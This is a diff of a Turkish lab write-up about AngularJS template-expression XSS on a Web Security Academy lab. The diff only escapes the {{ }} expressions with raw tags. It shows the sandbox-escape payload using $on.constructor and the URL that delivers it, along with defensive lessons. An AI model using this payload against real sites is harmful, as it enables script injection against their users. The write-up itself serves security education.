@@ -29,7 +29,7 @@ Sayfa kaynağında `<body>` etiketinde `ng-app` özniteliği dikkat çekiyor:
 <body ng-app>
 ```
 
-Bu, tüm sayfa gövdesinin bir AngularJS uygulaması olarak işlendiğini gösteriyor. AngularJS, DOM içindeki `{{ }}` çift süslü parantez ifadelerini otomatik olarak bulur ve JavaScript olarak değerlendirir.
+Bu, tüm sayfa gövdesinin bir AngularJS uygulaması olarak işlendiğini gösteriyor. AngularJS, DOM içindeki `{% raw %}{{ }}{% endraw %}` çift süslü parantez ifadelerini otomatik olarak bulur ve JavaScript olarak değerlendirir.
 
 Arama yapıldığında terim HTML gövdesinde yansıyor:
 
@@ -51,24 +51,24 @@ GET /?search=<script>alert(1)</script> HTTP/2
 
 Açılı parantezler (`<`, `>`) ve çift tırnaklar (`"`) HTML varlıklarına dönüştürülmüş. Yeni HTML etiketi enjekte etmek mümkün değil.
 
-Ancak sayfa AngularJS kapsamında. AngularJS, `{{ }}` içindeki ifadeleri bir sandbox ortamında değerlendirir. Eski AngularJS sürümlerinde (1.x) bu sandbox atlanabilir:
+Ancak sayfa AngularJS kapsamında. AngularJS, `{% raw %}{{ }}{% endraw %}` içindeki ifadeleri bir sandbox ortamında değerlendirir. Eski AngularJS sürümlerinde (1.x) bu sandbox atlanabilir:
 
 ```http
-GET /?search={{1+1}} HTTP/2
+GET /?search={% raw %}{{1+1}}{% endraw %} HTTP/2
 ```
 
 ```html
 <h1>0 search results for '2'</h1>
 ```
 
-Sayfa `2` gösteriyorsa AngularJS ifadeyi **değerlendirdi** demektir. `{{ }}` karakterleri HTML'de özel bir anlam taşımaz; sunucu tarafındaki kodlama bunları etkilemez.
+Sayfa `2` gösteriyorsa AngularJS ifadeyi **değerlendirdi** demektir. `{% raw %}{{ }}{% endraw %}` karakterleri HTML'de özel bir anlam taşımaz; sunucu tarafındaki kodlama bunları etkilemez.
 
 ## İstismar
 
 AngularJS 1.x sandbox'ını atlamak için `constructor` zinciri kullanılır. `$on` AngularJS scope'unda mevcut bir nesnedir ve `constructor` üzerinden `Function` yapıcısına erişim sağlar:
 
 ```text
-{{$on.constructor('alert(1)')()}}
+{% raw %}{{$on.constructor('alert(1)')()}}{% endraw %}
 ```
 
 Adım adım:
@@ -80,7 +80,7 @@ Adım adım:
 Payload URL'e yerleştirilir:
 
 ```text
-https://<lab-id>.web-security-academy.net/?search={{$on.constructor('alert(1)')()}}
+https://<lab-id>.web-security-academy.net/?search={% raw %}{{$on.constructor('alert(1)')()}}{% endraw %}
 ```
 
 Sayfa yüklendiğinde AngularJS ifadeyi değerlendirir ve `alert(1)` çalışır.
@@ -92,7 +92,7 @@ Sayfa yüklendiğinde AngularJS ifadeyi değerlendirir ve `alert(1)` çalışır
 
 İki faktör bir araya geliyor:
 
-1. **AngularJS kapsamı:** `ng-app` özniteliği sayfa gövdesinin tamamını AngularJS uygulaması olarak işaretliyor. Framework, DOM'daki `{{ }}` ifadelerini otomatik olarak tarayıp değerlendiriyor.
+1. **AngularJS kapsamı:** `ng-app` özniteliği sayfa gövdesinin tamamını AngularJS uygulaması olarak işaretliyor. Framework, DOM'daki `{% raw %}{{ }}{% endraw %}` ifadelerini otomatik olarak tarayıp değerlendiriyor.
 2. **Kullanıcı girdisi kapsam içinde:** Arama terimi, `ng-app` kapsamındaki HTML'e yazılıyor. AngularJS bu girdiyi de tarar ve ifade olarak değerlendirir.
 
 Sunucu tarafında uygulanan HTML kodlama (`<`, `>`, `"`) AngularJS ifadelerini engellemez çünkü `{`, `}`, `$`, `.` gibi karakterler kodlanmamıştır.
@@ -113,6 +113,6 @@ Sunucu tarafında uygulanan HTML kodlama (`<`, `>`, `"`) AngularJS ifadelerini e
 
 ## Çıkarımlar
 
-- XSS yalnızca HTML etiketi enjeksiyonu değildir. Framework'lerin şablon ifade mekanizmaları (AngularJS `{{ }}`, Vue `{{ }}` vb.) ayrı bir saldırı yüzeyi oluşturur.
-- Sunucu tarafında açılı parantezleri kodlamak bu saldırıyı engellemez; `{{ }}` karakterleri HTML'de zararsızdır ama AngularJS için anlamlıdır.
+- XSS yalnızca HTML etiketi enjeksiyonu değildir. Framework'lerin şablon ifade mekanizmaları (AngularJS `{% raw %}{{ }}{% endraw %}`, Vue `{% raw %}{{ }}{% endraw %}` vb.) ayrı bir saldırı yüzeyi oluşturur.
+- Sunucu tarafında açılı parantezleri kodlamak bu saldırıyı engellemez; `{% raw %}{{ }}{% endraw %}` karakterleri HTML'de zararsızdır ama AngularJS için anlamlıdır.
 - Sayfanın hangi JavaScript framework'lerini kullandığını tespit etmek (DevTools'ta `angular.version`, `ng-app`, `ng-controller` gibi işaretler) test stratejisini belirler.
